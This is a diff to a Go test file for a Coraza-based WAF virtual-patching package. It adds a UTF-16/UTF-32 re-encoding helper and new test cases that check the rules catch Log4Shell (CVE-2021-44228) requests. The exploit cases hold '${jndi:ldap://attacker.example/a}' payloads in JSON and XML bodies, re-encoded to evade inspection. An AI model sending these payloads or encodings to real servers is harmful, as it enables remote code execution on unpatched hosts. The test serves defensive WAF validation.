@@ -1,12 +1,14 @@
 package vpatch
 
 import (
+	"encoding/binary"
 	"errors"
 	"net/url"
 	"regexp"
 	"strconv"
 	"strings"
 	"testing"
+	"unicode/utf16"
 
 	"github.com/corazawaf/coraza/v3"
 )
@@ -72,6 +74,38 @@ func verdict(t *testing.T, directives string, r request) (int, []int) {
 // JSONEscape is the JSON escape of one UTF-16 code unit, built with an
 // explicit backslash so no tool or literal can decode it first.
 func JSONEscape(hex string) string { return string(rune(0x5c)) + "u" + hex }
+
+// encodeUTF re-encodes s as UTF-16 (width 2) or UTF-32 (width 4), little or
+// big endian, with a byte order mark when bom is set: a whole body that JSON
+// parsers following RFC 4627 detection, and every XML parser, decode alone.
+func encodeUTF(s string, width int, bigEndian, bom bool) string {
+	var units []uint32
+	if bom {
+		units = append(units, 0xfeff)
+	}
+	for _, r := range s {
+		if width == 2 {
+			for _, u := range utf16.Encode([]rune{r}) {
+				units = append(units, uint32(u))
+			}
+		} else {
+			units = append(units, uint32(r))
+		}
+	}
+	var b []byte
+	for _, u := range units {
+		unit := make([]byte, 4)
+		if bigEndian {
+			binary.BigEndian.PutUint32(unit, u)
+			unit = unit[4-width:]
+		} else {
+			binary.LittleEndian.PutUint32(unit, u)
+			unit = unit[:width]
+		}
+		b = append(b, unit...)
+	}
+	return string(b)
+}
 
 // multipart builds a multipart/form-data body with one part.
 func multipart(disposition, content string) string {
@@ -158,6 +192,32 @@ var catalogCases = map[string]struct {
 				body:    `{"name":"Jane","tags":["a","b"]}`},
 		},
 	},
+}
+
+func init() {
+	// Whole-body re-encodings (#4118 re-review), as exploit and benign cases.
+	c := catalogCases["CVE-2021-44228"]
+	exploit := `{"name":"${jndi:ldap://attacker.example/a}"}`
+	for _, e := range []struct {
+		name, contentType string
+		width             int
+		bigEndian, bom    bool
+	}{
+		{"UTF-16LE json, no BOM or charset", "application/json", 2, false, false},
+		{"UTF-16BE json with a BOM", "application/json; charset=utf-16", 2, true, true},
+		{"UTF-32BE json", "application/json", 4, true, false},
+		{"UTF-32LE json with a BOM", "application/json", 4, false, true},
+	} {
+		c.exploits = append(c.exploits, request{name: e.name, method: "POST", uri: "/api",
+			headers: map[string]string{"Content-Type": e.contentType}, body: encodeUTF(exploit, e.width, e.bigEndian, e.bom)})
+	}
+	c.exploits = append(c.exploits, request{name: "UTF-16 xml", method: "POST", uri: "/api",
+		headers: map[string]string{"Content-Type": "application/xml"},
+		body:    encodeUTF(`<?xml version="1.0" encoding="UTF-16"?><a>${jndi:ldap://attacker.example/a}</a>`, 2, false, true)})
+	c.benign = append(c.benign, request{name: "UTF-16 json with a template", method: "POST", uri: "/api",
+		headers: map[string]string{"Content-Type": "application/json; charset=utf-16"},
+		body:    encodeUTF(`{"greeting":"hello ${name}, see ${url}"}`, 2, false, true)})
+	catalogCases["CVE-2021-44228"] = c
 }
 
 // Every catalog entry blocks its exploit requests and passes benign ones, in a
